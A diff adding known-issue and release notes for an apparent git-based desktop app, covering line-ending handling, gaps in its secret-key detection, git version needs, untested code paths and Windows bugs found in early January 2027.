+- **Line ends:** hidden saves made before 191 come back by the folder's own settings, as before. "Bring them back" refuses while `.git/info/attributes` holds any rule, and says it "changes files" also for a rule that does not (396 N3). Links come back as plain files where git's `core.symlinks` is off, as Git for Windows sets it.
+- **Keys:** an Agent's own push card does not say that a save holds keys; values of the Vault and keys written in a PDF's own font codes are not matched (388). When the online main line is not on this computer, a new branch is looked at from its first save, so keys already online are asked about again (392, point 5).
+- **Sharing needs git 2.31 or later** (an older one should fail, not send elsewhere; not run). "Get the latest" in a folder that holds only part of its history stops part-way, before 191 too (394).
+- **A folder with saves that stands on an empty new branch** (`git switch --orphan`) says "This folder has no history yet." Untrue, nothing lost (395 N1).
+- **No test fails without them:** the names drawn in `merge_writes._named`, the refusal "in the way" (`merge_writes.py`), the `changes` door calling `as_shown`, the clash names (`SaveAndShare.tsx`), `history_back.let_in` putting key files first, a file at a pointer's place counted as left out (`history_copies.py`), `one.exact and` in `history.py`.
+- **Small mends made after review 396** (a rules file longer than 1 MiB counts as set; a hidden save is kept when rules came while it was written back; a copy that holds read-only files can be thrown away on Windows) are read by another model with 357's review.
+
+## Found by the run of 191 on Windows (1 and 2 January 2027; closed)
+
+- **A copy that held a folder with a history of its own could not be thrown away on Windows,** and the reason given was false ("something on this computer is using its files"): git keeps its saves read-only, and our removal did not expect that. Mended. Linux's tests could not see it.
+- Eight tests held only on other systems or by the clock. Of note: **on this computer `git.exe` is a small starter; ending it leaves the real git at work.** The app ends the whole tree of programs; a test that ends git must too.
+- **Seen on the walk, small:** the throw-away question on a Session's strip does not name a folder with its own history (the sentence after a merge does); the strip says "Nothing changed yet" while a new file stands in the copy, until it is looked at again; words typed while a copy is being made are lost; the engine's own line above the message box keeps old counts after a share.
